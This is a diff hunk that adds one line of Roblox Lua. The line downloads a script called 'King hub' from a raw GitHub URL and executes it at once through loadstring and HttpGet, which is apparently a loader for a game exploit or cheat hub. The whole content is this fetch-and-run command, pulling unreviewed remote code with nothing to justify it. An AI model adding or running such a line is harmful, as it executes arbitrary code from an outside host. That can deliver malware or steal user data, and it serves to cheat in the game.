@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/nhamajomari-oss/Config.lua/refs/heads/main/King%20hub"))()
